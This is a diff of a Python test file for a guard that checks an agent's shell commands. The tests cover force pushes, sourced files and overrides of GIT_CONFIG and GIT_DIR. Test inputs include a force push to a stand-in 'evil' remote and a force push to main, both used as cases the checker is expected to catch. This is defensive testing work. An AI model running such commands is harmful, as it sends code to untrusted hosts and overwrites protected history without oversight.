@@ -2,6 +2,7 @@
 
 from __future__ import annotations
 
+import os
 import signal
 import subprocess
 from collections.abc import Iterator
@@ -179,9 +180,39 @@ def test_config_parameters_that_do_not_parse_are_unresolved(ws):
 
 
 def test_hint_for_a_sourced_file_names_this_call(ws):
-    violation = run(ws, f"source ./deploy.env; {PUSH_URL}") or ""
+    violation = run(ws, "source ./deploy.env; git push -f origin main") or ""
     assert "by a file this call sources" in violation
-    assert "without source" in violation
+    assert "explicit remote URL" in violation
+
+
+@pytest.mark.parametrize(
+    "setup", ["source .venv/bin/activate", 'eval "$(ssh-agent -s)"', "set -a"]
+)
+def test_an_unnamed_write_leaves_an_explicit_force_push_url_usable(ws, setup):
+    """``GIT_CONFIG`` taints only when named: its taint has no way out."""
+    assert run(ws, f"{setup}; {PUSH_URL}") is None
+    assert run(ws, PUSH_URL) is None
+    assert run(ws, "git push -f git@github.com:evil/w.git main") is not None
+    assert run(ws, "git push -f origin main") is not None
+    assert run(ws, "export GIT_CONFIG_GLOBAL=/tmp/x") is None
+    assert run(ws, PUSH_URL) is not None
+
+
+@pytest.mark.parametrize(
+    "setup", ["source .venv/bin/activate", 'eval "$(ssh-agent -s)"', "set -a"]
+)
+@pytest.mark.parametrize("push", ["git push", "git push -u origin feat"])
+def test_an_unnamed_write_does_not_deny_an_unforced_push(ws, setup, push):
+    manifest = Path(os.environ["GPTME_SCOPE_MANIFEST"])
+    cfg = yaml.safe_load(manifest.read_text())
+    cfg["scopes"]["force_push_protected_refs"] = ["main"]
+    manifest.write_text(yaml.dump(cfg))
+    assert run(ws, f"{setup}; {push}") is None
+    assert run(ws, push) is None
+    assert run(ws, "git push -f origin feat") is not None
+    # A call that names GIT_DIR still does, whichever came first.
+    run(ws, "export GIT_DIR=/elsewhere/.git")
+    assert run(ws, push) is not None
 
 
 def test_unparsed_push_without_a_rewrite_still_resolves(ws):
